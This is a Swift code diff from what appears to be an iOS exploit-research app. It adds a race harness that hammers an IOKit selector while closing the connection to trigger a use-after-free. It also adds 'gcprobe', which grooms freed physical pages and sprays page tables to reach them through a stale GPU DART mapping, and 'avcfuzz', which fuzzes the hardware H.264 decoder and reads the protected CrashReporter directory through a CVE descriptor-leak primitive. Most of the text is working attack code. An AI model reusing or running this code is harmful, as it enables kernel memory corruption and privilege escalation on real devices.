+                        // [client+0xf1] not-ready guard, so nothing refuses that
+                        // late registration; the stale (key,freed-uc) node
+                        // survives in the shared ctx list at ctx+0x188 and the
+                        // next surface op (notify-all-walk -> consume-B ->
+                        // worker 0x9c66018) dereferences the freed client at
+                        // [client+0xd8] / [client+0x108].
+                        let stop = UnsafeMutablePointer<Bool>.allocate(capacity: 1)
+                        stop.pointee = false
+                        let base = UInt64(bitPattern: Int64(i)) &* 0x1000000
+                                 &+ UInt64(bitPattern: Int64(cycle)) &* 0x10000
+                        let grp = DispatchGroup()
+                        grp.enter()
+                        DispatchQueue.global().async {
+                            var ok = 0, dup = 0, err = 0, calls = 0
+                            var badArg = 0, notReady = 0, notOpen = 0, other = 0
+                            while !stop.pointee {
+                                let key = base &+ UInt64(calls) &+ 1
+                                calls += 1
+                                let rc = sel17Insert(conn, key,
+                                                     key | 0x8000_0000_0000_0000, wake)
+                                switch UInt32(bitPattern: rc) {
+                                case 0x00000000: ok += 1
+                                case 0xe00002c9: dup += 1
+                                case 0xe00002c2: badArg += 1; err += 1
+                                case 0xe00002d8: notReady += 1; err += 1
+                                case 0xe00002bc: notOpen += 1; err += 1
+                                default:         other += 1; err += 1
+                                }
+                            }
+                            lock.lock()
+                            insOk += ok; insDup += dup; insErr += err
+                            insCalls += calls
+                            insBadArg += badArg; insNotReady += notReady
+                            insNotOpen += notOpen; insOther += other
+                            lock.unlock()
+                            grp.leave()
+                        }
+                        // `delay` (µs) sweeps where the close lands relative to
+                        // the start of the insert hammer; the race window is
+                        // entered once the sweep has run.
+                        let delay = min(max(num("delay", 1), 0), 20000)
+                        if delay > 0 { usleep(UInt32(delay)) }
+                        if doubleClose {
+                            doubleRacingClose(conn)
+                        } else {
+                            _ = ioClose(conn)  // teardown races the hammer
+                        }
+                        stop.pointee = true
+                        _ = grp.wait(timeout: .now() + 2)
+                        stop.deallocate()
+                    } else if doubleClose {
+                        doubleRacingClose(conn)
+                    } else {
+                        _ = ioClose(conn)
+                    }
+                    lock.lock(); churns += 1; lock.unlock()
+                }
+                if wake != 0 { mach_port_deallocate(mach_task_self_, wake) }
+            } else {
+                // Surface storm, split create/drop vs lookup like iosrace.
+                var localCreated = 0, localLooked = 0, localMiss = 0
+                let isLookup = ((i - churners) % 2 == 1)
+                while Date() < deadline {
+                    if isLookup {
+                        lock.lock(); let id = published; lock.unlock()
+                        if id != 0 {
+                            localLooked += 1
+                            if IOSurfaceLookup(id) == nil { localMiss += 1 }
+                        }
+                    } else {
+                        if let surf = IOSurfaceCreate(props as CFDictionary) {
+                            let id = IOSurfaceGetID(surf)
+                            lock.lock(); published = id; lock.unlock()
+                            localCreated += 1
+                            _ = IOSurfaceGetBaseAddress(surf)
+                        }
+                    }
+                }
+                lock.lock()
+                created += localCreated; looked += localLooked; lookMiss += localMiss
+                lock.unlock()
+            }
+        }
+
+        lines.append("  churn open/close cycles: \(churns)  (IOServiceOpen errors \(openErrs))")
+        lines.append("  racing double-close cycles: \(dblCycles), successful closes: \(dblOkCloses)"
+                     + "  (> churns ⇒ both closes took the same client)")
+        if sel17 > 0 {
+            lines.append("  sel17 async inserts: \(insCalls) calls,"
+                         + " ok=\(insOk) dup=\(insDup) err=\(insErr)")
+            lines.append("    rc histogram: badArg(0xe00002c2)=\(insBadArg)"
+                         + " notReady(0xe00002d8)=\(insNotReady)"
+                         + " notOpen(0xe00002bc)=\(insNotOpen)"
+                         + " other=\(insOther)")
+            if insNotReady > 0 {
+                lines.append("    [!!] 0xe00002d8 = kIOReturnNotReady: the 27.2"
+                             + " not-ready guard is PRESENT (unexpected on 24A446)")
+            }
+        }
+        lines.append("  surface create+drop: \(created)")
+        lines.append("  lookups: \(looked)  (misses \(lookMiss))")
         lines.append("  survived: no panic. The race did not fire in this window;")
         lines.append("  it proves nothing either way, and is safe to repeat.")
         return lines.joined(separator: "\n") + "\n"
@@ -2737,6 +3987,750 @@ final class BuiltinShell: ShellLike {
         }
         lines.append("  verdict: a primitive that reports own=wiped AND reuse=0 " +
                      "only zeroed the VA — do not build the §4B groom on it")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - gcprobe command (§4B decisive wiring / recycling test)
+    //
+    // The noCopy arm's readback is CANARY after munmap, and that one
+    // observation is ambiguous: the frame may be WIRED (Metal pinned it, so
+    // munmap dropped only the VA) or it may be RELEASED but not recycled
+    // before the fire. The MADV_DONTNEED "wiring-probe" that first suggested
+    // "WIRED" was invalid — DONTNEED is a global no-op on this build — so the
+    // question was never actually answered, and the whole noCopy route (the
+    // only §4B arm that completes) rests on it.
+    //
+    // This answers it directly and without relying on madvise semantics:
+    //
+    //   1. mmap a multi-page anon region R, canary-fill it.
+    //   2. Wrap it with makeBuffer(bytesNoCopy:) so AGX takes a DART mapping.
+    //   3. Prime blit B -> dst (the device reads R through the mapping; a
+    //      canary readback proves the mapping is real).
+    //   4. munmap R and record the phys_footprint drop (a wire ref keeps the
+    //      frames accounted; a real free drops them).
+    //   5. HEAVY groom: drill HOLD_MB of fresh anonymous pages painted with a
+    //      pattern, then SPRAY sparse page-table zones. Any page drawn from
+    //      the free list is now visibly ours.
+    //   6. Fire blit B -> dst2 and classify what the device read:
+    //        canary     -> R was NEVER reusable        => WIRED. noCopy is dead.
+    //        pattern    -> R was released, reused as a data page (reachable).
+    //        structured -> §4D HIT: R reused as a page-table page.
+    //        zeros      -> released + reused zero-filled (reachable).
+    //        other      -> something else occupies the frame.
+    //
+    // A canary hit is decisive for wiring ONLY because the grow really
+    // happened; the held-MB and footprint columns bound the pressure applied,
+    // so a null result is reported with its coverage, never as proof.
+    private func physFootprint() -> UInt64 {
+        var info = task_vm_info_data_t()
+        var count = mach_msg_type_number_t(
+            MemoryLayout<task_vm_info_data_t>.size / MemoryLayout<integer_t>.size)
+        let kr = withUnsafeMutablePointer(to: &info) {
+            $0.withMemoryRebound(to: integer_t.self, capacity: Int(count)) {
+                task_info(mach_task_self_, task_flavor_t(TASK_VM_INFO), $0, &count)
+            }
+        }
+        return kr == KERN_SUCCESS ? UInt64(info.phys_footprint) : 0
+    }
+
+    /// Per-task VM accounting (TASK_VM_INFO), in bytes. Reported as a proxy,
+    /// not as proof: `resident` counts the task's mapped+present pages, and
+    /// `device` is the task's device/IOKit ledger. A `bytesNoCopy` bind that
+    /// hands our pages to an IOSurface/IOMemoryDescriptor shows up as a
+    /// resident+device step that `munmap` does NOT undo when the descriptor
+    /// keeps the backing wired. (Deliberately NOT host_statistics64: the
+    /// system-wide free/wire counters were observed not to move across a
+    /// 1.4 GB groom, so they are not trustworthy at this granularity on this
+    /// runtime and were removed rather than reported.)
+    private func taskVM() -> (resident: UInt64, internal_: UInt64,
+                              device: UInt64, footprint: UInt64) {
+        var info = task_vm_info_data_t()
+        var count = mach_msg_type_number_t(
+            MemoryLayout<task_vm_info_data_t>.size / MemoryLayout<integer_t>.size)
+        let kr = withUnsafeMutablePointer(to: &info) {
+            $0.withMemoryRebound(to: integer_t.self, capacity: Int(count)) {
+                task_info(mach_task_self_, task_flavor_t(TASK_VM_INFO), $0, &count)
+            }
+        }
+        guard kr == KERN_SUCCESS else { return (0, 0, 0, 0) }
+        return (UInt64(info.resident_size), UInt64(info.internal),
+                UInt64(info.device), UInt64(info.phys_footprint))
+    }
+
+    private func cmdGCProbe(args: [String]) -> String {
+        let holdMB = args.first.flatMap { Int($0) } ?? 2048
+        let sprayZones = args.dropFirst().first.flatMap { Int($0) } ?? 4096
+        // Ordering under test. "early" frees R first, then applies pressure
+        // (tests whether brute pressure ever reaches a frame freed early);
+        // "late" drains the free list FIRST and frees R into the shallow head
+        // (tests head-of-list reuse — the ordering that can actually land R in
+        // a fresh page-table page).
+        let mode = (args.count > 2 ? args[2] : "late").lowercased()
+        // R size in KB (arg 4). Bigger R makes the wire-count delta unambiguous.
+        let rKB = args.count > 3 ? (Int(args[3]) ?? 4096) : 4096
+        let page = Int(vm_page_size)
+
+        var lines = ["gcprobe — §4B decisive wiring/recycling test " +
+                     "(hold=\(holdMB)MB spray=\(sprayZones) zones, order=\(mode), page=\(page))"]
+
+        guard let dev = MTLCreateSystemDefaultDevice() else {
+            return lines.joined(separator: "\n") + "\n  no MTLDevice (AGX unreachable)\n"
+        }
+        guard let queue = dev.makeCommandQueue() else {
+            return lines.joined(separator: "\n") + "\n  no MTL command queue\n"
+        }
+
+        // R must be many frames so the wire-vs-free decision is visible in the
+        // footprint and in the system wire count.
+        let len = rKB * 1024
+        guard let R = mmap(nil, len, PROT_READ | PROT_WRITE,
+                           MAP_ANON | MAP_PRIVATE, -1, 0),
+              Int(bitPattern: R) != -1 else {
+            return lines.joined(separator: "\n") + "\n  mmap R failed errno=\(errno)\n"
+        }
+
+        // Unique 16-byte needle, repeated across R.
+        var needle = [UInt8](Core.canaryPrefix)          // 12 bytes
+        needle += [0x47, 0x43, 0x50, 0x00]               // 'G','C','P',0
+        let needleData = Data(needle)
+        let blocks = len / needle.count
+        let rb = R.assumingMemoryBound(to: UInt8.self)
+        for i in 0..<blocks {
+            for j in 0..<needle.count { rb[i * needle.count + j] = needle[j] }
+        }
+        let f0 = physFootprint()
+        let v0 = taskVM()
+        let rPages = UInt64(len / page)
+
+        guard let B = dev.makeBuffer(bytesNoCopy: R, length: len,
+                                     options: .storageModeShared, deallocator: nil) else {
+            munmap(R, len)
+            return lines.joined(separator: "\n") + "\n  makeBuffer(bytesNoCopy:) failed\n"
+        }
+        let fBind = physFootprint()
+        let vBind = taskVM()
+        guard let dst = dev.makeBuffer(length: len, options: .storageModeShared),
+              let dst2 = dev.makeBuffer(length: len, options: .storageModeShared),
+              let dst3 = dev.makeBuffer(length: len, options: .storageModeShared) else {
+            munmap(R, len)
+            return lines.joined(separator: "\n") + "\n  dst buffer alloc failed\n"
+        }
+        memset(dst.contents(), 0, len)
+        memset(dst2.contents(), 0, len)
+        memset(dst3.contents(), 0, len)
+
+        func blit(_ from: MTLBuffer, _ to: MTLBuffer) throws {
+            guard let cb = queue.makeCommandBuffer(),
+                  let enc = cb.makeBlitCommandEncoder() else {
+                throw Fault(reason: "gcprobe: command buffer unavailable")
+            }
+            enc.copy(from: from, sourceOffset: 0, to: to, destinationOffset: 0, size: len)
+            enc.endEncoding()
+            cb.commit()
+            cb.waitUntilCompleted()
+            if let e = cb.error { throw Fault(reason: "gcprobe blit: \(e)") }
+        }
+        func head(_ b: MTLBuffer) -> Data { Data(bytes: b.contents(), count: needle.count) }
+
+        // Phase 1: bind proof — device reads R as-is.
+        do { try blit(B, dst) } catch {
+            munmap(R, len)
+            return lines.joined(separator: "\n") + "\n  prime blit failed: \(error)\n"
+        }
+        let primeOK = head(dst) == needleData
+
+        // Phase 2: MUTATE R after the bind, before the fire. If the device
+        // still reads the ORIGINAL canary, bytesNoCopy did not use our pages —
+        // Metal copied the bytes and the mapping points at its private copy.
+        memset(R, 0x77, len)
+        do { try blit(B, dst2) } catch {
+            munmap(R, len)
+            return lines.joined(separator: "\n") + "\n  mutate blit failed: \(error)\n"
+        }
+        let mutationSeen = (head(dst2).allSatisfy { $0 == 0x77 })
+        let bindMode = mutationSeen ? "direct (device reads our pages)"
+                                    : "COPY (device reads Metal's own copy)"
+
+        var held: [(UnsafeMutableRawPointer, Int)] = []
+        var heldMB = 0
+        let chunk = 64 * 1024 * 1024
+        func grow() {
+            while heldMB + 64 <= holdMB {
+                let avail = os_proc_available_memory()
+                if avail > 0 && avail < 700 * 1024 * 1024 { break }
+                guard let p = mmap(nil, chunk, PROT_READ | PROT_WRITE,
+                                   MAP_ANON | MAP_PRIVATE, -1, 0),
+                      Int(bitPattern: p) != -1 else { break }
+                memset(p, 0x99, chunk)          // fault + paint every page
+                held.append((p, chunk))
+                heldMB += 64
+            }
+        }
+        // Sparse PT spray: 32 MB spacing forces a fresh 16K-granule L3 page
+        // table per zone; fault exactly one page per zone.
+        let zone = 32 * 1024 * 1024
+        var sprayed = 0
+        var sprayErrno: Int32 = 0
+        func spray() {
+            for _ in 0..<sprayZones {
+                guard let p = mmap(nil, zone, PROT_READ | PROT_WRITE,
+                                   MAP_ANON | MAP_PRIVATE | MAP_NORESERVE, -1, 0),
+                      Int(bitPattern: p) != -1 else { sprayErrno = errno; break }
+                memset(p, 0x5a, 1)
+                held.append((p, zone))
+                sprayed += 1
+            }
+        }
+
+        let f1 = physFootprint()
+        let v1 = taskVM()
+        let f2: UInt64
+        var v2 = v1
+        if mode == "early" {
+            munmap(R, len)
+            f2 = physFootprint()
+            v2 = taskVM()
+            grow()
+            spray()
+        } else {
+            grow()
+            munmap(R, len)
+            f2 = physFootprint()
+            v2 = taskVM()
+            spray()
+        }
+        let f3 = physFootprint()
+        let v3 = taskVM()
+
+        // Phase 4: fire the device read again through the mapping.
+        var verdict = "blit-failed"
+        var detail = ""
+        var pasText = ""
+        do {
+            try blit(B, dst3)
+            let got = Data(bytes: dst3.contents(), count: len)
+            let scan = Core.classifyPages(got, tag: needleData, pageSize: page)
+            if Data(got.prefix(needle.count)) == needleData {
+                verdict = "canary"
+            } else if got.allSatisfy({ $0 == 0x77 }) {
+                verdict = "pattern-0x77"
+            } else if scan.structured > 0 {
+                verdict = "structured"
+                pasText = scan.pas.prefix(4).map { String(format: "%#llx", $0) }
+                    .joined(separator: ",")
+            } else if got.allSatisfy({ $0 == 0x99 }) {
+                verdict = "pattern-0x99"
+            } else if got.allSatisfy({ $0 == 0 }) {
+                verdict = "zeros"
+            } else {
+                verdict = "other"
+                detail = " head=" + got.prefix(16).map { String(format: "%02x", $0) }.joined()
+            }
+        } catch {
+            verdict = "blit-error: \(error)"
+        }
+
+        lines.append(String(format: "  R=%d KB canary-filled · prime device-read %@",
+                            len / 1024, primeOK ? "OK (mapping is real)" : "MISMATCH"))
+        lines.append("  bind mode after in-place mutate: \(bindMode)")
+        lines.append("  footprint KB: alloc=\(f0 / 1024) bind=\(fBind / 1024) " +
+                     "preMunmap=\(f1 / 1024) postMunmap=\(f2 / 1024) postGroom=\(f3 / 1024)")
+        let drop = f1 >= f2 ? (f1 - f2) / 1024 : 0
+        lines.append("  munmap footprint drop = \(drop) KB " +
+                     "(≈\(len / 1024) KB ⇒ freed; ≈0 ⇒ wired)")
+        // Per-task accounting, in KB. `resident` steps up when the bind hands
+        // our frames to a device descriptor, and stays up only if the backing
+        // is retained past our munmap. This is a proxy, not proof — the
+        // decisive column is the FIRE verdict below.
+        func d(_ a: UInt64, _ b: UInt64) -> String {
+            let x = Int64(b) - Int64(a)
+            return (x >= 0 ? "+" : "") + "\(x / 1024)K"
+        }
+        let vr = "R=\(rPages)pg"
+        lines.append("  task \(vr): resident0=\(v0.resident / 1024)K " +
+                     "device0=\(v0.device / 1024)K | " +
+                     "bind Δres=\(d(v0.resident, vBind.resident)) Δdev=\(d(v0.device, vBind.device)) | " +
+                     "munmap Δres=\(d(v1.resident, v2.resident)) Δdev=\(d(v1.device, v2.device)) | " +
+                     "groom Δres=\(d(v2.resident, v3.resident)) Δdev=\(d(v2.device, v3.device))")
+        lines.append("  groom held=\(heldMB)MB + spray=\(sprayed) PT zones" +
+                     (sprayErrno != 0 ? " (stopped errno=\(sprayErrno))" : ""))
+        lines.append("  FIRE verdict: \(verdict)" +
+                     (pasText.isEmpty ? "" : " pas=[\(pasText)]") + detail)
+
+        switch verdict {
+        case "canary":
+            lines.append("  ⇒ The device still reads the ORIGINAL canary, which " +
+                         "we overwrote with 0x77 — Metal copied the bytes: noCopy " +
+                         "has no stale DART mapping to form §4B.")
+        case "pattern-0x77":
+            lines.append("  ⇒ R's frame was not re-drawn (still holds 0x77) under " +
+                         "order=\(mode) with \(heldMB)MB held + \(sprayed) PT zones. " +
+                         "Measured result (STATUS item 70): the frame never reaches " +
+                         "the VM free list — the AGX/IOSurface descriptor built for " +
+                         "the bytesNoCopy bind keeps the pages wired, so munmap drops " +
+                         "only the task mapping. §4B cannot form on this route.")
+        case "pattern-0x99":
+            lines.append("  ⇒ RELEASED, reused as a DATA page: munmap returned the " +
+                         "frame and the groom drew + painted it. noCopy premise holds.")
+        case "zeros":
+            lines.append("  ⇒ RELEASED, reused zero-filled: munmap returned the " +
+                         "frame; it was drawn as an anon page. noCopy premise holds.")
+        case "structured":
+            lines.append("  ⇒ §4D HIT: the freed frame came back as a PAGE-TABLE " +
+                         "page and the device read its PTEs through the stale " +
+                         "mapping. This is the condition §4B needs.")
+        case "other":
+            lines.append("  ⇒ RELEASED but now holds other content — frame is " +
+                         "reachable; inspect the head bytes.")
+        default:
+            lines.append("  ⇒ inconclusive — see error above.")
+        }
+
+        for (p, n) in held { munmap(p, n) }
+        _ = B; _ = dst; _ = dst2; _ = dst3
+        RaceTrace.trace("gcprobe[\(mode)]: bind=\(bindMode) verdict=\(verdict) " +
+                        "drop=\(drop)KB held=\(heldMB)MB spray=\(sprayed)")
+        return lines.joined(separator: "\n") + "\n"
+    }
+
+    // MARK: - avcfuzz (out-of-process AVC decode campaign)
+    //
+    // The escalation target is the decode path that does NOT run in this
+    // process. Measured on-device 2026-11-02 (`vtprobe 1`): dyld image count
+    // 948 -> 948 across a completed decode, i.e. the AVC decoder executes in a
+    // system process. A memory-safety bug there is therefore not a self-crash.
+    //
+    // The corpus is generated on the host (`lab/avcfuzz.py`) and executed here:
+    // each entry is one Annex-B access unit that differs from a known-good
+    // base in exactly ONE semantic field (SPS geometry/crop counts, PPS slice
+    // groups and ref-idx defaults, slice first_mb/frame_num/POC/ref-idx
+    // overrides, truncation). Attribution is free because the mutation is
+    // named and singular.
+    //
+    // HONESTY BOUNDARIES:
+    //   - The oracle is the CrashReporter directory, reached through the
+    //     CVE-2026-112706 descriptor-vending primitive (CMFdLeak). If that
+    //     primitive refuses, enumerateNames returns [] and the oracle is VOID;
+    //     the run says so instead of reporting "no hits".
+    //   - A decode status != 0 is NOT a hit. Only a NEW crash report is. Most
+    //     of this corpus is *supposed* to be rejected by validation.
+    //   - A crash report proves something outside us died; it does not by
+    //     itself prove memory corruption. Triage is by process name and by
+    //     replaying the saved mutant with `vtprobe-ext`.
+    //   - A silence after many entries is a weak negative: decoder
+    //     hardening and input validation are exactly what we are measuring.
+    private struct AVCEntry {
+        let name: String
+        let data: [UInt8]
+    }
+
+    private static func avcNalType(_ u: [UInt8]) -> Int {
+        u.isEmpty ? -1 : Int(u[0] & 0x1F)
+    }
+
+    private static func avcSplit(_ d: [UInt8]) -> [[UInt8]] {
+        var units: [[UInt8]] = []
+        var cur: [UInt8] = []
+        var i = 0
+        while i < d.count {
+            if i + 3 < d.count, d[i] == 0, d[i + 1] == 0, d[i + 2] == 0, d[i + 3] == 1 {
+                if !cur.isEmpty { units.append(cur) }
+                cur = []; i += 4; continue
+            }
+            if i + 2 < d.count, d[i] == 0, d[i + 1] == 0, d[i + 2] == 1 {
+                if !cur.isEmpty { units.append(cur) }
+                cur = []; i += 3; continue
+            }
+            cur.append(d[i]); i += 1
+        }
+        if !cur.isEmpty { units.append(cur) }
+        return units
+    }
+
+    /// first_mb_in_slice, after emulation-prevention removal.
+    private static func avcFirstMB(_ nal: [UInt8]) -> Int? {
+        guard nal.count > 1 else { return nil }
+        var rb: [UInt8] = []
+        var zeros = 0
+        for j in 1..<nal.count {
+            if zeros >= 2 && nal[j] == 3 { zeros = 0; continue }
+            zeros = nal[j] == 0 ? zeros + 1 : 0
+            rb.append(nal[j])
+        }
+        var bitIdx = 0
+        func bit() -> Int? {
+            guard bitIdx < rb.count * 8 else { return nil }
+            let v = Int((rb[bitIdx >> 3] >> (7 - (bitIdx & 7))) & 1)
+            bitIdx += 1
+            return v
+        }
+        var z = 0
+        while true {
+            guard let b = bit() else { return nil }
+            if b == 1 { break }
+            z += 1
+            if z > 31 { return nil }
+        }
+        if z == 0 { return 0 }
+        var suffix = 0
+        for _ in 0..<z {
+            guard let b = bit() else { return nil }
+            suffix = (suffix << 1) | b
+        }
+        return (1 << z) - 1 + suffix
+    }
+
+    /// Group NAL units into access units, mirroring lab/avcfuzz.py
+    /// `access_units()` exactly. A new AU starts at a parameter set / SEI / AUD
+    /// *only once the current AU already holds a slice*, or at a slice whose
+    /// first_mb_in_slice == 0 once the current AU already holds a slice. Leading
+    /// SPS/PPS/SEI therefore belong to the picture they introduce — that is the
+    /// H.264 7.4.1.2.4 boundary rule, and it is what lets an entry carry a real
+    /// decoder state transition (mid-stream SPS/PPS, or a spliced second
+    /// picture) rather than a single-picture exercise.
+    private static func avcAccessUnits(_ units: [[UInt8]]) -> [[[UInt8]]] {
+        var aus: [[[UInt8]]] = []
+        var cur: [[UInt8]] = []
+        var haveSlice = false
+        for u in units {
+            let t = avcNalType(u)
+            var starts = false
+            if !cur.isEmpty && haveSlice {
+                if t == 7 || t == 8 || t == 6 || t == 9 {
+                    starts = true
+                } else if t == 1 || t == 5, (avcFirstMB(u) ?? -1) == 0 {
+                    starts = true
+                }
+            }
+            if starts {
+                aus.append(cur)
+                cur = []
+                haveSlice = false
+            }
+            cur.append(u)
+            if t == 1 || t == 5 { haveSlice = true }
+        }
+        if !cur.isEmpty { aus.append(cur) }
+        return aus
+    }
+
+    /// The corpus format written by lab/avcfuzz.py:
+    ///   "AVCF" | u32 version | u32 count | { u16 nameLen | name | u32 len | data }
+    private static func avcLoadCorpus(_ path: String) -> (entries: [AVCEntry], why: String) {
+        guard let raw = FileManager.default.contents(atPath: path) else {
+            return ([], "no such file: \(path)")
+        }
+        let b = [UInt8](raw)
+        func u16(_ o: Int) -> Int { o + 1 < b.count ? (Int(b[o]) << 8 | Int(b[o + 1])) : -1 }
+        func u32(_ o: Int) -> Int {
+            guard o + 3 < b.count else { return -1 }
+            return (Int(b[o]) << 24) | (Int(b[o + 1]) << 16) | (Int(b[o + 2]) << 8) | Int(b[o + 3])
+        }
+        guard b.count >= 12, b[0] == 0x41, b[1] == 0x56, b[2] == 0x43, b[3] == 0x46 else {
+            return ([], "bad magic (not an AVCF corpus)")
+        }
+        let version = u32(4), count = u32(8)
+        guard version == 1, count >= 0 else { return ([], "unsupported version \(version)") }
+        var off = 12
+        var entries: [AVCEntry] = []
+        entries.reserveCapacity(count)
+        for _ in 0..<count {
+            let nl = u16(off); off += 2
+            guard nl >= 0, off + nl <= b.count else { return (entries, "truncated name") }
+            let name = String(decoding: b[off..<(off + nl)], as: UTF8.self); off += nl
+            let dl = u32(off); off += 4
+            guard dl >= 0, off + dl <= b.count else { return (entries, "truncated data") }
+            entries.append(AVCEntry(name: name, data: Array(b[off..<(off + dl)])))
+            off += dl
+        }
+        return (entries, "ok \(entries.count) entries, \(b.count) B")
+    }
+
+    /// CrashReporter contents via the daemon-vended descriptor. `.ips` only.
+    private static func avcCrashSet() -> Set<String> {
+        Set(CMFdLeak.enumerateNames(
+            path: "/private/var/mobile/Library/Logs/CrashReporter", limit: 400)
+            .filter { $0.hasSuffix(".ips") })
+    }
+
+    /// Collapse the `-YYYY-MM-DD-HHMMSS` + `-N` suffixes to a process name so a
+    /// hit reads "mediaserverd" rather than five timestamps.
+    private static func avcProcName(_ report: String) -> String {
+        var base = report
+        if base.hasSuffix(".ips") { base.removeLast(4) }
+        let parts = base.split(separator: "-")
+        if parts.count > 2 { return parts.dropLast(2).joined(separator: "-") }
+        return base
+    }
+
+    private func cmdAVCFuzz(args: [String]) -> String {
+        let corpusName = args.first ?? "corpus.bin"
+        let start = args.count > 1 ? (Int(args[1]) ?? 0) : 0
+        let count = args.count > 2 ? (Int(args[2]) ?? 0) : 0        // 0 = to the end
+        let budget = args.count > 3 ? (Double(args[3]) ?? 90) : 90   // seconds
+        let settle = args.count > 4 ? (Double(args[4]) ?? 0.35) : 0.35
+        // arg 5: "hw" requires the hardware decoder. Without it VT may silently
+        // fall back to a software decoder, and a bug there is a userspace escape
+        // rather than a kernel-driver bug — the two are not the same target.
+        let requireHW = args.count > 5 && args[5].lowercased() == "hw"
+
+        let path = corpusName.hasPrefix("/") ? corpusName : (docDir + "/" + corpusName)
+        let (all, why) = Self.avcLoadCorpus(path)
+        var lines = ["avcfuzz — out-of-process AVC decode campaign",
+                     "  corpus: \(path) — \(why)"]
+        guard !all.isEmpty else { return lines.joined(separator: "\n") + "\n" }
+
+        let lo = min(max(start, 0), all.count)
+        let hi = count > 0 ? min(lo + count, all.count) : all.count
+        guard lo < hi else {
+            return lines.joined(separator: "\n") + "\n  nothing to do (lo=\(lo) hi=\(hi))\n"
+        }
+        let slice = Array(all[lo..<hi])
+
+        // Oracle baseline. Zero reports means the vending primitive refused and
+        // the run cannot attribute anything — say it, do not run blind.
+        let before = Self.avcCrashSet()
+        lines.append("  oracle baseline: \(before.count) .ips report(s) visible")
+        if before.isEmpty {
+            lines.append("  ⚠ ORACLE VOID: CrashReporter is not enumerable through the " +
+                         "vended descriptor, so 'no hit' would be meaningless here")
+        }
+        lines.append("  entries [\(lo)..<\(hi)] of \(all.count), budget \(Int(budget))s, " +
+                     "settle \(settle)s")
+
+        let logPath = docDir + "/avcfuzz.log"
+        func log(_ s: String) {
+            let line = String(format: "%.3f %@\n", Date().timeIntervalSince1970, s)
+            if let fh = FileHandle(forWritingAtPath: logPath) {
+                defer { try? fh.close() }
+                fh.seekToEndOfFile()
+                fh.write(line.data(using: .utf8)!)
+                fh.synchronizeFile()
+            } else {
+                try? line.write(toFile: logPath, atomically: true, encoding: .utf8)
+            }
+        }
+        log("=== avcfuzz \(lo)..<\(hi) baseline=\(before.count) reports ===")
+
+        let began = Date()
+        var decoded = 0, timeouts = 0, consecTimeouts = 0
+        var hwDecodes = 0, swDecodes = 0
+        var statusHist: [Int32: Int] = [:]
+        var newReports: [String] = []
+        var hitEntry: String? = nil
+        var oracleChecked = 0
+
+        for (idx, e) in slice.enumerated() {
+            if Date().timeIntervalSince(began) > budget { break }
+
+            let units = Self.avcSplit(e.data)
+            // Format description from the FIRST SPS + FIRST PPS. A mid-stream
+            // parameter set (the spsmid.* class) is deliberately NOT folded in
+            // here — it must travel in-band with its picture, which is the state
+            // transition under test.
+            guard let spsNal = units.first(where: { Self.avcNalType($0) == 7 }),
+                  let ppsNal = units.first(where: { Self.avcNalType($0) == 8 }) else {
+                log("#\(lo + idx) \(e.name): no SPS/PPS — skipped")
+                continue
+            }
+            var psBlob = Data()
+            var offsets: [(Int, Int)] = []
+            for u in [spsNal, ppsNal] {
+                offsets.append((psBlob.count, u.count))
+                psBlob.append(contentsOf: u)
+            }
+            var fmt: CMFormatDescription?
+            let st1 = psBlob.withUnsafeBytes { raw -> OSStatus in
+                guard let base = raw.bindMemory(to: UInt8.self).baseAddress else { return -1 }
+                var ptrs = offsets.map { base + $0.0 }
+                var sizes = offsets.map { $0.1 }
+                return CMVideoFormatDescriptionCreateFromH264ParameterSets(
+                    allocator: kCFAllocatorDefault, parameterSetCount: ptrs.count,
+                    parameterSetPointers: &ptrs, parameterSetSizes: &sizes,
+                    nalUnitHeaderLength: 4, formatDescriptionOut: &fmt)
+            }
+            guard st1 == noErr, let fmt = fmt else {
+                log("#\(lo + idx) \(e.name): format desc failed \(st1)")
+                continue
+            }
+
+            // Fresh session per entry: a decoder left in a bad state by entry
+            // N must not decide entry N+1.
+            var session: VTDecompressionSession?
+            let attrs: [String: Any] = [
+                kCVPixelBufferPixelFormatTypeKey as String:
+                    kCVPixelFormatType_420YpCbCr8BiPlanarVideoRange,
+            ]
+            let st2 = VTDecompressionSessionCreate(
+                allocator: kCFAllocatorDefault, formatDescription: fmt,
+                decoderSpecification: requireHW
+                    ? [kVTVideoDecoderSpecification_RequireHardwareAcceleratedVideoDecoder
+                        as String: true] as CFDictionary
+                    : nil,
+                imageBufferAttributes: attrs as CFDictionary,
+                outputCallback: nil, decompressionSessionOut: &session)
+            guard st2 == noErr, let session = session else {
+                log("#\(lo + idx) \(e.name): session create \(st2)")
+                continue
+            }
+            // Which decoder actually ran? A software fallback is out-of-process
+            // but NOT the kernel AVD driver, so the target differs materially.
+            var hwRef: CFTypeRef?
+            if VTSessionCopyProperty(
+                session,
+                key: kVTDecompressionPropertyKey_UsingHardwareAcceleratedVideoDecoder,
+                allocator: kCFAllocatorDefault, valueOut: &hwRef) == noErr,
+               let isHW = hwRef as? Bool {
+                if isHW { hwDecodes += 1 } else { swDecodes += 1 }
+            }
+
+            // Split into access units (mirrors lab/avcfuzz.py access_units()).
+            // The 2-AU corpus classes (xsp.* splice, spsmid.* mid-stream
+            // parameter set) only exist as a decoder state transition, so a
+            // single-sample runner would silently truncate every one of them to
+            // AU1 and measure nothing. Cap at 8 AUs so one pathological entry
+            // cannot stall the batch.
+            let aus = Array(Self.avcAccessUnits(units).prefix(8))
+
+            // One local decode of one length-prefixed AVCC sample. Returns
+            // (status, frameCount); -900 marks a timeout and never counts as a
+            // hit on its own.
+            func decodeSample(_ sample: Data) -> (OSStatus, Int) {
+                var bb: CMBlockBuffer?
+                let st3 = sample.withUnsafeBytes { raw -> OSStatus in
+                    guard let base = raw.baseAddress else { return -1 }
+                    let r = CMBlockBufferCreateWithMemoryBlock(
+                        allocator: kCFAllocatorDefault, memoryBlock: nil,
+                        blockLength: sample.count, blockAllocator: kCFAllocatorDefault,
+                        customBlockSource: nil, offsetToData: 0, dataLength: sample.count,
+                        flags: 0, blockBufferOut: &bb)
+                    guard r == noErr, let bb = bb else { return r }
+                    return CMBlockBufferReplaceDataBytes(with: base, blockBuffer: bb,
+                                                         offsetIntoDestination: 0,
+                                                         dataLength: sample.count)
+                }
+                guard st3 == noErr, let bb = bb else { return (st3, 0) }
+                var sb: CMSampleBuffer?
+                var timing = CMSampleTimingInfo(duration: CMTime(value: 1, timescale: 30),
+                                                presentationTimeStamp: .zero,
+                                                decodeTimeStamp: .invalid)
+                let st4 = CMSampleBufferCreateReady(
